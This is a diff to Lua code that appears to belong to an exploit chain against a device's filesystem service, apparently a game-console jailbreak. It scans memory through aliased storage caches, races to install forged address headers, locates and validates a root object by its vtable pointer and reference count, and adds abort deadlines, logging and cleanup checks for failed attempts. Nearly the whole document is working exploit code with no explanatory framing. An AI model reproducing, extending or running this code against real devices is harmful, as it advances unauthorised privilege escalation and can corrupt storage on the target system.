@@ -55,7 +55,17 @@ local function unused_cache_tail(tail_str)
 end
 
 function S.attach(M)
-    function M.discover_metadata_anchors(rt, fs, config, seed_plan, candidate_handle, capture_buf, log_fn)
+    -- Read-only scan stop predicate: MINUS/stop flag, or a budget started on the first poll.
+    function M.make_scan_stop(rt, should_stop, budget_ms)
+        local deadline = nil
+        return function()
+            if should_stop and should_stop() then return true end
+            if not deadline then deadline = rt.now_ms() + (budget_ms or 45000) end
+            return rt.now_ms() >= deadline
+        end
+    end
+
+    function M.discover_metadata_anchors(rt, fs, config, seed_plan, candidate_handle, capture_buf, log_fn, should_stop)
         local function log(msg) if log_fn then log_fn(msg) end end
         local seed = seed_plan.target
         local src_len = 0x500000
@@ -64,6 +74,10 @@ function S.attach(M)
         local links, seen = {}, {}
 
         for chunk_idx = 0, (src_len / config.ROOT_CAPTURE_CHUNK) - 1 do
+            if should_stop and should_stop() then
+                log("METADATA: scan aborted (stop/deadline)")
+                return {ok = false, anchors = {}, aborted = true}
+            end
             local chunk_addr = seed + chunk_idx * config.ROOT_CAPTURE_CHUNK
             local cr = M.read_fs_address_bytes(rt, fs, config, seed_plan, candidate_handle,
                 chunk_addr, config.ROOT_CAPTURE_CHUNK, capture_buf, src_win)
@@ -78,6 +92,10 @@ function S.attach(M)
 
         local anchors, anchor_seen = {}, {}
         for _, pool_start in ipairs(bounds.candidates) do
+            if should_stop and should_stop() then
+                log("METADATA: anchor probes aborted (stop/deadline)")
+                return {ok = false, anchors = {}, aborted = true}
+            end
             local anchor_addr = pool_start + 0x3a00000
             local aligned_start = seed_plan.addressBias +
                 math_floor((anchor_addr - seed_plan.addressBias) / config.ROOT_CAPTURE_CHUNK) * config.ROOT_CAPTURE_CHUNK
@@ -121,13 +139,17 @@ function S.attach(M)
         return {ok = true, anchors = anchors}
     end
 
-    function M.inspect_fsp_identity_targets(rt, fs, config, address_plan, candidate_handle, capture_buf, log_fn)
+    function M.inspect_fsp_identity_targets(rt, fs, config, address_plan, candidate_handle, capture_buf, log_fn, should_stop)
         local function log(msg) if log_fn then log_fn(msg) end end
         local opened = fs.open_domain_session()
-        if not opened then return {ok = false} end
+        if not opened then
+            log("ROOT: domain session open failed")
+            return {ok = false}
+        end
         local domain_id = opened.rootObj
         if domain_id == 0 or domain_id > 0x4000 then
             rt.close_handle(opened.handle)
+            log(str_format("ROOT: domain id 0x%x out of range", domain_id))
             return {ok = false}
         end
 
@@ -185,12 +207,18 @@ function S.attach(M)
         local prev_tail_addr = 0
 
         for chunk_idx = 0, config.ROOT_CAPTURE_CHUNKS - 1 do
+            if should_stop and should_stop() then
+                rt.close_handle(opened.handle)
+                log(str_format("ROOT: scan aborted at chunk %d (stop/deadline)", chunk_idx))
+                return {ok = false, aborted = true}
+            end
             local chunk_off  = start_offset + chunk_idx * config.ROOT_CAPTURE_CHUNK
             local chunk_addr = capture_start + chunk_idx * config.ROOT_CAPTURE_CHUNK
             rt.memset(capture_buf, 0xA5, config.ROOT_CAPTURE_CHUNK)
             local rep = fs.ipc_storage_read(candidate_handle, chunk_off, config.ROOT_CAPTURE_CHUNK, capture_buf)
             if rep.error ~= 0 or not rt.has_byte_different_fast(capture_buf, config.ROOT_CAPTURE_CHUNK, 0xA5) then
                 rt.close_handle(opened.handle)
+                log(str_format("ROOT: capture chunk %d unreadable (rc=%s)", chunk_idx, tostring(rep.error)))
                 return {ok = false}
             end
             local chunk_str = rt.rd(capture_buf, config.ROOT_CAPTURE_CHUNK)
@@ -286,6 +314,11 @@ function S.attach(M)
         local groups = FS.group_domain_candidates(domain_candidates)
         local table_matches = {}
         for _, grp in ipairs(groups) do
+            if should_stop and should_stop() then
+                rt.close_handle(opened.handle)
+                log("ROOT: domain table scan aborted (stop/deadline)")
+                return {ok = false, aborted = true}
+            end
             if FS.range_contains(capture_start, config.ROOT_CAPTURE_SIZE, grp.manager, 0x20) then
                 local mr = M.read_fs_address_bytes(rt, fs, config, address_plan, candidate_handle, grp.manager, 0x20, capture_buf)
                 if mr.ok then
@@ -331,18 +364,21 @@ function S.attach(M)
 
         if #table_matches ~= 1 then
             rt.close_handle(opened.handle)
+            log(str_format("ROOT: domain table matches=%d (need 1)", #table_matches))
             return {ok = false, rootCandidateRetryable = true}
         end
         local located = table_matches[1]
         local rr = M.read_fs_address_bytes(rt, fs, config, address_plan, candidate_handle, located.object, 0x40, capture_buf)
         if not rr.ok then
             rt.close_handle(opened.handle)
+            log("ROOT: root object read failed")
             return {ok = false, rootCandidateRetryable = true}
         end
         local root_vptr = P.u64(rr.str, 0)
         local root_ref  = P.u32(rr.str, 0x38)
         if root_vptr ~= located.rootVptr or root_ref == 0 or root_ref >= 0x1000000 then
             rt.close_handle(opened.handle)
+            log(str_format("ROOT: root object rejected (vptr=0x%x ref=0x%x)", root_vptr, root_ref))
             return {ok = false, rootCandidateRetryable = true}
         end
 
@@ -365,12 +401,15 @@ function S.attach(M)
         local after_r = M.read_fs_address_bytes(rt, fs, config, address_plan, candidate_handle, located.object, 0x40, capture_buf)
         if not during_ok or not after_r.ok or after_r.str ~= baseline_str then
             rt.close_handle(opened.handle)
+            log(str_format("ROOT: clone refcount challenge failed (clones=%d during=%s after=%s)",
+                #clones, tostring(during_ok), tostring(after_r.ok)))
             return {ok = false, rootCandidateRetryable = true}
         end
 
         local root_pid = P.u64(baseline_str, 0x30)
         if root_pid <= 1 or root_pid >= 0x1000000 then
             rt.close_handle(opened.handle)
+            log(str_format("ROOT: root pid 0x%x out of range", root_pid))
             return {ok = false}
         end
 
@@ -392,6 +431,9 @@ function S.attach(M)
         local save_b = check_backend(P.u64(baseline_str, 0x20), P.u64(baseline_str, 0x28), 0x28)
         if not nca_b or not save_b or not retained_cache then
             rt.close_handle(opened.handle)
+            log(str_format("ROOT: backend check failed (nca=%s save=%s retained=%s arrays=%d owners=%d)",
+                tostring(nca_b ~= nil), tostring(save_b ~= nil), tostring(retained_cache ~= nil),
+                #retained_arrays, #retained_owners))
             return {ok = false}
         end
 
@@ -424,6 +466,48 @@ function S.attach(M)
         }
     end
 
+    -- After invalidation, prove the alias is gone: prefix must match through the candidate
+    -- handle, then a fresh IStorage must read the original bytes at 0 and at the alias offset.
+    local function verify_invalidated_candidate_cache(rt, fs, handles, alias_res, check_off, exp_check_hex, buf)
+        alias_res = alias_res or {}
+        local expected_prefix = alias_res.primeHex
+        local expected_alias  = alias_res.aliasControlHex
+        -- A real 32-char readback is required: two failed reads would compare as "" == "".
+        local has_baseline = type(expected_prefix) == "string" and #expected_prefix == 32
+            and type(expected_alias) == "string" and #expected_alias == 32
+            and type(exp_check_hex) == "string" and #exp_check_hex == 32
+            and expected_prefix ~= expected_alias
+        if not has_baseline then return false, "baseline-unavailable" end
+
+        rt.memset(buf, 0xA5, 16)
+        local cp = fs.ipc_storage_read(handles.candidateHandle, 0, 16, buf)
+        local candidate_prefix = (cp.error == 0) and P.hex(rt.rd(buf, 16)) or ""
+        if candidate_prefix ~= expected_prefix then
+            return false, "candidate-prefix-mismatch"
+        end
+
+        rt.close_handle(handles.candidateHandle)
+        handles.candidateHandle = 0
+        local fresh = fs.open_content_storage(handles.rootSession)
+        if fresh == 0 then return false, "fresh-storage-open-failed" end
+
+        rt.memset(buf, 0xA5, 16)
+        local f0 = fs.ipc_storage_read(fresh, 0, 16, buf)
+        local fresh_prefix = (f0.error == 0) and P.hex(rt.rd(buf, 16)) or ""
+        rt.memset(buf, 0xA5, 16)
+        local f1 = fs.ipc_storage_read(fresh, check_off, 16, buf)
+        local fresh_alias = (f1.error == 0) and P.hex(rt.rd(buf, 16)) or ""
+        rt.close_handle(fresh)
+
+        if f0.error ~= 0 or f1.error ~= 0 then
+            return false, "fresh-storage-read-failed"
+        end
+        if fresh_prefix ~= expected_prefix or fresh_alias ~= exp_check_hex then
+            return false, "fresh-storage-readback-mismatch"
+        end
+        return true
+    end
+
     function M.retire_and_cleanup_attempt(rt, fs, setup, config, campaign_state, alias_res, promoted_ok, log_fn)
         local function log(msg) if log_fn then log_fn(msg) end end
         local RACE = require("s2_race")
@@ -431,45 +515,65 @@ function S.attach(M)
         local workers_safe = (campaign_state == nil) or (campaign_state.workerStateSafe == true)
         local retained_active = alias_res and alias_res.retainedEndpointActive == true
         local safe_to_retry = workers_safe and not retained_active
+        -- Unverified = an alias header may still be installed and nothing proved it removed.
+        local cache_retirement_unverified = false
+        local candidate_open = (handles.candidateHandle or 0) ~= 0
+        -- No alias_res with an open candidate: the alias phase threw, so a header may be live.
+        local retirement_required = (alias_res ~= nil and alias_res.candidateCacheNeedsRetirement == true)
+            or (alias_res == nil and candidate_open)
 
-        if not promoted_ok and handles.candidateHandle and handles.candidateHandle ~= 0 then
+        if not promoted_ok and candidate_open then
             if not workers_safe or retained_active then
                 safe_to_retry = false
-            elseif alias_res and alias_res.candidateCacheNeedsRetirement then
+                cache_retirement_unverified = retirement_required
+            elseif retirement_required then
                 log("RETIRE: clearing candidate cache valid byte with 16x 0x42")
                 local retire_bytes = {}
                 for i = 1, 16 do retire_bytes[i] = 0x42 end
                 local ret_res = RACE.install_address_header(rt, fs, setup, config, campaign_state, retire_bytes, "cache-retire", log_fn)
                 if not ret_res.ok or not campaign_state.workerStateSafe then
                     safe_to_retry = false
+                    cache_retirement_unverified = true
                 else
                     local vbuf = rt.alloc_page(0x1000)
-                    local check_off = alias_res.activeReadOffset or config.ALIAS_OFFSET
-                    local exp_hex = alias_res.aliasControlHex
-                    if alias_res.activeReadOffset and handles.storageHandle and handles.storageHandle ~= 0 then
+                    local check_off = (alias_res and alias_res.activeReadOffset) or config.ALIAS_OFFSET
+                    local exp_hex = alias_res and alias_res.aliasControlHex or ""
+                    if alias_res and alias_res.activeReadOffset and handles.storageHandle and handles.storageHandle ~= 0 then
                         rt.memset(vbuf, 0x5A, 16)
                         local r0 = fs.ipc_storage_read(handles.storageHandle, check_off, 16, vbuf)
                         exp_hex = (r0.error == 0) and P.hex(rt.rd(vbuf, 16)) or ""
                     end
-                    if fs.ipc_storage_invalidate(handles.candidateHandle, 0, config.STORAGE_SIZE or 0x40000000) ~= 0 then
-                        safe_to_retry = false
+                    local inv_rc = fs.ipc_storage_invalidate(handles.candidateHandle, 0, config.STORAGE_SIZE or 0x40000000)
+                    local verified, verify_stage = false, "invalidate-failed"
+                    if inv_rc == 0 then
+                        verified, verify_stage = verify_invalidated_candidate_cache(
+                            rt, fs, handles, alias_res, check_off, exp_hex or "", vbuf)
                     else
-                        rt.memset(vbuf, 0xA5, 16)
-                        local r1 = fs.ipc_storage_read(handles.candidateHandle, check_off, 16, vbuf)
-                        local hex1 = (r1.error == 0) and P.hex(rt.rd(vbuf, 16)) or ""
-                        if exp_hex == "" or hex1 ~= exp_hex then
-                            safe_to_retry = false
-                        end
+                        log(str_format("RETIRE: cache invalidate failed rc=0x%x", inv_rc))
+                    end
+                    if verified then
+                        log("RETIRE: invalidated; fresh storage reads the original bytes")
+                    else
+                        safe_to_retry = false
+                        cache_retirement_unverified = true
+                        log("RETIRE: cache readback unconfirmed (" .. tostring(verify_stage) .. ")")
                     end
                 end
             end
-            if safe_to_retry then
+            if safe_to_retry and handles.candidateHandle ~= 0 then
                 rt.close_handle(handles.candidateHandle)
                 handles.candidateHandle = 0
             end
         end
 
-        if (promoted_ok or safe_to_retry) and handles.savedHandle and handles.savedHandle ~= 0 then
+        if cache_retirement_unverified then
+            -- Never touch /hole or the dirty file while an alias may be live; leave it to the
+            -- power cycle (upstream 18c6f48).
+            log("CLEANUP: /hole deferred; cache retirement unverified. Hard reboot required.")
+            safe_to_retry = false
+        end
+
+        if (promoted_ok or safe_to_retry) and not cache_retirement_unverified and handles.savedHandle and handles.savedHandle ~= 0 then
             fs.ipc_file_invalidate(handles.savedHandle, setup.dirtyFilePath, config.DIRTY_FILE_SIZE)
             fs.remove_scratch_tree(handles.savedHandle, setup.SCRATCH_DIR)
             local check_hole = fs.ipc_get_entry_type(handles.savedHandle, setup.SCRATCH_DIR)
